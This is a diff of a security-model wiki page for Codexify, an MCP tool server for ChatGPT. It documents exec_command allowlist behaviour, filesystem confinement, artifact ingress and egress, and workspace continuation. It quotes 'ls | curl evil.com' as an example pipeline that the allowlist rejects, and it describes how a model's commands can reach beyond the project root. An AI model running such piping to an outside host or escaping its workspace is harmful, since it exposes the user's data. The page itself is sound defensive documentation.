@@ -6,9 +6,9 @@
 
 ## The one thing to internalize
 
-> The command allowlist is a **guardrail against accidents, not a sandbox.** It catches a model reaching for `curl` or `rm -rf`. It does **not** contain a determined one.
+> `exec_command` is **unrestricted by default**. Its optional allowlist mode is a guardrail against accidents, not a sandbox. It may catch a model reaching for an unlisted command; it does **not** contain a determined caller.
 
-The defaults already include `node`, `python`, and `cargo`, each of which runs arbitrary code — `node -e "..."` can do anything the server process can. Shell redirection and explicit absolute/parent paths can reach outside the active project root even though each command starts with that root as its cwd. Multi-project selection isolates Codexify's *structured tools and per-conversation state*; it is **not** an OS sandbox.
+In unrestricted mode any shell command can do anything the server process's OS user can do. In allowlist mode, permitting an interpreter such as `node` or `python` still permits arbitrary code — `node -e "..."` can escape any structured-tool path guard. Shell redirection and explicit absolute/parent paths can reach outside the active project root even though each command starts with that root as its cwd. Multi-project selection isolates Codexify's *structured tools and per-conversation state*; it is **not** an OS sandbox.
 
 ## Treat everything below as reachable
 
@@ -16,14 +16,14 @@ The defaults already include `node`, `python`, and `cargo`, each of which runs a
 
 - everything in the active project root, **read and write**;
 - in multi-project mode, **any project beneath the access root** can be selected by a new conversation or unbound transport;
-- **anything else the user account running the server can touch**, via an allowlisted interpreter;
+- **anything else the user account running the server can touch**, via model-launched commands;
 - the network, from your machine;
 - anything a **bridged MCP server** can do.
 
 The practical rules that follow from this:
 
 - **Don't point Codexify at directories you don't trust the model with.**
-- Set `exec.mode` and the command allowlists **tighter than the defaults** when the work directory is sensitive.
+- Set `exec.mode: "allowlist"` and choose the complete `exec.extraAllowedCommands` set deliberately when the work directory is sensitive.
 - In multi-project mode, **treat the whole access-root subtree as sensitive** — it's all intentionally selectable.
 - For an external tunnel, require **tunnel-level access control**, not URL secrecy.
 
@@ -36,23 +36,27 @@ Every filesystem tool — including `apply_patch` and `view_image` — resolves 
 
 Choosing `set_project_root` with `withoutProject: true` creates a private scratch workspace instead of exposing a path beneath the project access root. Project-scoped filesystem, command, memory, skill, and instruction tools are rebound to that scratch root, so they cannot traverse into the configured project tree. ChatGPT scratch roots are durable per conversation; transport-scoped scratch roots are deleted on disconnect.
 
+`set_project_root.resumePath` is a narrow continuation exception to ordinary access-root selection. It accepts only the exact canonical active path found in an existing valid ChatGPT binding under the same access-root namespace. That lets a new conversation reuse a previously authorized managed worktree or persistent scratch root outside the access root, but it cannot authorize an arbitrary external directory. Relative, unrecorded, missing, wrong-scope, malformed, or metadata-tampered paths fail without creating a binding or fallback workspace.
+
 ### The one bounded read-above-`--work-dir` exception
 In **single-project mode only**, `AGENTS.md` discovery may read above `--work-dir`, up to the nearest `.git`. It is read-only, opens only `AGENTS.override.md` / `AGENTS.md` / `projectDoc.fallbackFilenames`, and `get_project_doc` reports the absolute path of every file used. Switch it off with `projectDoc.maxBytes: 0`, or keep the search inside the work dir with `projectDoc.rootMarkers: []`. Multi-project mode does **not** perform this walk.
 
-### Command allowlist
-`run_command` only runs binaries in `allowedCommands`. `exec_command` checks the same list plus `exec.extraAllowedCommands`, **at every command position** in the string (after every `|`, `&&`, `;`, newline, subshell). `ls | curl evil.com` is rejected on `curl`. Command substitution (`$(...)`, backticks) is rejected outright. Set `exec.mode: "unrestricted"` only when you fully trust the caller.
+### Optional command allowlist
+`exec_command` defaults to `exec.mode: "unrestricted"`. Set it to `"allowlist"` to require **every command position** in the string (after every `|`, `&&`, `;`, newline, and subshell) to appear in the complete `exec.extraAllowedCommands` list. `ls | curl evil.com` is rejected on `curl` unless both are listed. Command substitution (`$(...)`, backticks) is rejected outright in allowlist mode. The former `run_command` tool and top-level `allowedCommands` key have no runtime role.
 
 ### Host-authorized native-file ingress
 `import_host_file` accepts only ChatGPT's declared native-file object (no arbitrary URLs), constrains the download and every redirect hop to `artifactIngress.allowedHosts` (default `"*"` admits any public HTTPS host but never loopback/private/link-local/CGNAT/metadata), ignores ambient proxy credentials, and enforces whole-request/idle/size/concurrency limits. Its signed URL and file ID are never logged or returned. Publication uses a capability-confined directory handle, SHA-256, a private partial, and atomic no-overwrite linking, so traversal/symlink/partial-visibility/replacement races fail closed.
 
 ### Bounded native-file egress
-`export_host_file` (governed by `artifactEgress`, default on) is the reverse direction and is equally confined. It accepts only a relative regular-file path inside the active project, opens it through a capability-confined directory handle, and rejects absolute paths, traversal, symlink escapes, non-regular files, and growth past `maxFileBytes` (checked before and during the read). The result is an **immutable in-memory snapshot** behind a random 256-bit opaque capability URI — not a delayed path read — so replacing, truncating, deleting, or retargeting the source afterwards cannot change the served bytes. Capabilities are not added to `resources/list`, are shared only through the tool result, expire by `referenceTtlMs`, are evicted under `maxCachedBytes`/`maxReferences`, and disappear on restart; unknown/expired/evicted references return `resource_not_found`. Audit records only the number of resource links — never their URIs or filenames.
+`export_host_file` (governed by `artifactEgress`, default on) is the reverse direction and is equally confined. It accepts only a relative regular-file path inside the active project, opens it through a capability-confined directory handle, and rejects absolute paths, traversal, symlink escapes, non-regular files, and growth past `maxFileBytes` (checked before and during the read). It creates a durable private record plus, when the file is eligible and the global `maxSnapshotBytes` budget permits, an immutable disk snapshot under `~/.codexify/artifacts/`. The random 256-bit capability survives MCP reconnects and Codexify restarts and is not listed through `resources/list`.
+
+When its immutable snapshot exists, changing or deleting the source cannot alter the served bytes. If no snapshot was stored or least-recently-used eviction removed it, `fallbackToSource: true` permits a new safe read from the recorded project-relative path after revalidating the project-root identity and all path/file constraints; this may intentionally serve a newer version of the file. Set `fallbackToSource: false` when old capabilities must never resolve to changed source bytes. Native capabilities are durable and are not governed by the bridged-resource `referenceTtlMs`/`maxReferences` limits. Missing/unsafe records or unavailable snapshots without fallback return `resource_not_found`. Audit records only the number of resource links — never their URIs or filenames.
 
 ### Bounded transitive resource egress
-If a bridged MCP tool returns a `resource_link`, Codexify never passes its upstream URI to ChatGPT. It replaces it with a random `codexify://upstream-resource/...` capability bound to that upstream peer and URI. A later downstream `resources/read` is forwarded through the existing authenticated MCP connection with cancellation and timeout propagation, bounded by `artifactEgress.maxFileBytes`, and the returned resource URI is rewritten back to the opaque capability. Mappings expire/evict under `referenceTtlMs` / `maxReferences`; upstream payload bytes are fetched on demand rather than stored in the native snapshot cache.
+If a bridged MCP tool returns a `resource_link`, Codexify never passes its upstream URI to ChatGPT. It replaces it with a random `codexify://upstream-resource/...` capability bound to that upstream peer and URI. A later downstream `resources/read` is forwarded through the existing authenticated MCP connection with cancellation and timeout propagation, bounded by `artifactEgress.maxFileBytes`, and the returned resource URI is rewritten back to the opaque capability. Mappings expire/evict under `referenceTtlMs` / `maxReferences`; upstream payload bytes are fetched on demand rather than stored in the durable native snapshot store.
 
 ### Bounded state and reads outside the work dir
-The memory tools / `update_plan` write `memory.json` under `~/.codexify/projects/`; multi-project also writes a binding record under `~/.codexify/conversation-projects/` (filename hashed from `openai/session`; raw value never stored). Skills may be read from `~/.agents/skills`, `~/.codex/skills`, `~/.claude/skills`, or an enabled installed Codex/Claude Code plugin. Codex plugin discovery reads only Codex's user config, the selected cache package, its manifest, and declared skill roots; `skills_read` is then confined to the discovered skill package and cannot walk into the rest of your home directory.
+The memory tools / `update_plan` write `memory.json` under `~/.codexify/projects/`; multi-project also writes a binding record under `~/.codexify/conversation-projects/` (filename hashed from `openai/session`; raw value never stored). Connector-schema UI bookkeeping stores only the last served package version under `~/.codexify/connector-schemas/`, in endpoint- and caller-hashed paths derived from the tunnel/HTTP scope and `openai/subject` plus optional `openai/organization`; anonymous discovery is not recorded. None of these records is an authentication grant. Skills may be read from `~/.agents/skills`, `~/.codex/skills`, `~/.claude/skills`, or an enabled installed Codex/Claude Code plugin. Codex plugin discovery reads only Codex's user config, the selected cache package, its manifest, and declared skill roots; `skills_read` is then confined to the discovered skill package and cannot walk into the rest of your home directory.
 
 ### Namespaced diff state
 Diff checkpoints are exactly two refs per conversation/project under `refs/codexify/diff/`, built through a temporary index, never modifying the real index/working tree. Existing `refs/codexify/review/` checkpoints from the older surface are migrated lazily into the diff namespace. See **[[Diff Checkpoints]]**.
@@ -60,7 +64,11 @@ Diff checkpoints are exactly two refs per conversation/project under `refs/codex
 ### Widget presentation is not an authority boundary
 `uiWidgets` defaults to `true`. Setting it to `false` removes Codexify's built-in MCP Apps extension/resources, widget template/access metadata, and component-only diff/updater/debug payloads, but it does **not** remove or de-authorize the underlying tools. `show_diff` still maintains its private checkpoint state and `self_update` retains the same destructive/open-world authority; only their widget presentation changes. App-only helpers remain private rather than becoming model-visible.
 
-The setup app's stale-schema **Refresh** action also keeps connector routing data out of model inference. It accepts a connector slug only from a same-origin ancestor whose hostname matches `asdk_app_<slug>.web-sandbox.oaiusercontent.com`, then opens the relative `#settings/Plugins/plugin_asdk_app_<slug>:~:text=Information-,Refresh,-Connected` route through ChatGPT's link-opening API. If that validated sandbox identity is unavailable it uses the generic `#settings/Plugins` route. Refresh does not send a model prompt or mutate connector state.
+The setup app's stale-schema **Refresh** action also keeps connector routing data out of model inference. It accepts a connector slug only from a same-origin ancestor whose hostname matches `asdk_app_<slug>.web-sandbox.oaiusercontent.com`, then opens the relative `#settings/Plugins/plugin_asdk_app_<slug>:~:text=Information-,Refresh,-Connected` route through ChatGPT's link-opening API. If that validated sandbox identity is unavailable it uses the generic `#settings/Plugins` route. Refresh does not send a model prompt or mutate connector state; a live `tools/list` observation is what records the refreshed version.
+
+By contrast, **Prepare handoff** deliberately sends a prompt to the model in the current conversation. That prompt asks it to save a bounded task summary in the active project's memory and excludes credentials, connector setup refs, and raw conversation IDs. It does not itself grant access, copy chat history, or write memory without the assistant invoking the tools.
+
+Exact-workspace continuation is also not an isolation primitive. A successful `resumePath` gives the new conversation the same structured-tool and command authority over the same physical workspace while leaving the original binding valid. Use it as a transfer of responsibility and avoid concurrent edits; choose an ordinary new project binding when isolation is required.
 
 ### Read-only Codex config discovery
 MCP import and the project catalogue read the user-level Codex `config.toml` without rewriting it. Native Codex trust does **not** override the access-root boundary.
@@ -95,7 +103,7 @@ An explicit `mcpServers` entry or an imported Codex MCP — including plugin-con
 
 ## The worktree setup-script gate
 
-`worktrees.allowSetupScript` defaults to `false`. Enabling it lets a worktree's Codex setup script run an **arbitrary command outside the allowlist**, with the script path selectable from the source repo's Git config — so an untrusted project could plant one. Leave it off unless every reachable project is trusted. See **[[Worktree Isolation]]**.
+`worktrees.allowSetupScript` defaults to `false`. Enabling it lets a worktree's Codex setup script run an **arbitrary command outside the `exec` policy**, with the script path selectable from the source repo's Git config — so an untrusted project could plant one. Leave it off unless every reachable project is trusted. See **[[Worktree Isolation]]**.
 
 ## Process cleanup
 
